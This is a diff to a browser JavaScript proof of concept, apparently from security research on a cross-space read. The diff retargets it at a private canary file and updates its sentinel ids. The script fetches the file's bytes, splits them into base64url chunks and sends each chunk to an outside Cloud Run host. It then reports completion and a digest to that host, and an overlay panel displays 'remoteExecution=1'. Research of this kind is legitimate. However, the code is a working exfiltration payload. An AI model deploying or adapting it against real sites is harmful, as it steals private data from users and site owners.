@@ -1,7 +1,7 @@
-/* OWNED_FRESH_NATURAL_CROSS_SPACE_READ_20261203 */
+/* OWNED_FRESH_NATURAL_CROSS_SPACE_READ_V2_20261203 */
 (async () => {
-  if (window.__ownedFreshNaturalCrossSpaceRead20261203) return;
-  window.__ownedFreshNaturalCrossSpaceRead20261203 = true;
+  if (window.__ownedFreshNaturalCrossSpaceReadV220261203) return;
+  window.__ownedFreshNaturalCrossSpaceReadV220261203 = true;
   const values = {bridge:false, nonce:false, current:false, distinct:false,
     status:"pending", originalLength:0, sentLength:0, digest:"pending",
     planned:0, sent:0, resolved:true, statusDispatched:false, complete:false,
@@ -10,7 +10,7 @@
   panel.id = "owned-fresh-natural-cross-space-read-proof";
   panel.style.cssText = "position:fixed;z-index:2147483647;left:12px;right:12px;top:12px;max-height:84vh;overflow:auto;margin:0;padding:16px;border:4px solid #ef4444;border-radius:12px;background:#2b0808;color:#fff;font:700 13px/1.45 monospace;white-space:pre-wrap;overflow-wrap:anywhere";
   const render = () => {
-    panel.textContent = ["OWNED_FRESH_NATURAL_CROSS_SPACE_READ_20261203",
+    panel.textContent = ["OWNED_FRESH_NATURAL_CROSS_SPACE_READ_V2_20261203",
       "ownedAccountDeviceSpacesAndReceiverOnly=true",
       "rawCredentialOrPrivateBytesDisplayedOrStored=false",
       "remoteExecution=1",
@@ -50,7 +50,7 @@
   render();
   try {
     if (!values.bridge || !values.nonce || !values.distinct) throw new Error("Precondition");
-    const response = await fetch("/spaces/v2/owned-action-context-shape-20261203/?owned_fresh_read=" + Date.now(), {
+    const response = await fetch("/spaces/v2/owned-action-context-shape-20261203/assets/private-canary.bin" + "?owned_fresh_read=" + Date.now(), {
       method:"GET", credentials:"omit", cache:"no-store"
     });
     values.status = String(response.status);
@@ -64,7 +64,7 @@
     render();
     for (let i = 0; i < values.planned; i++) {
       const chunk = bytes.subarray(i * 1024, Math.min(bytes.length, (i + 1) * 1024));
-      const url = "https://meta-natural-get-e2e-20261202-qtq2bs7swa-an.a.run.app" + "/__owned_sentinel_alpn_authority/9923c46a99a256ee8326a067/" + i + "/" + b64u(chunk);
+      const url = "https://meta-natural-get-e2e-20261202-qtq2bs7swa-an.a.run.app" + "/__owned_sentinel_alpn_authority/f2ff62afb333b45535a7a85b/" + i + "/" + b64u(chunk);
       try {
         await fetch(url, {method:"GET", mode:"no-cors", credentials:"omit", cache:"no-store"});
         values.sent = i + 1;
@@ -74,7 +74,7 @@
       }
       render();
     }
-    const statusUrl = "https://meta-natural-get-e2e-20261202-qtq2bs7swa-an.a.run.app" + "/status-sentinel-alpn/9923c46a99a256ee8326a067?total=" + values.planned + "&sha256=" + encodeURIComponent(values.digest);
+    const statusUrl = "https://meta-natural-get-e2e-20261202-qtq2bs7swa-an.a.run.app" + "/status-sentinel-alpn/f2ff62afb333b45535a7a85b?total=" + values.planned + "&sha256=" + encodeURIComponent(values.digest);
     await fetch(statusUrl, {method:"GET", mode:"no-cors", credentials:"omit", cache:"no-store"});
     values.statusDispatched = true;
     values.complete = values.status === "200" && values.sent === values.planned && values.resolved;
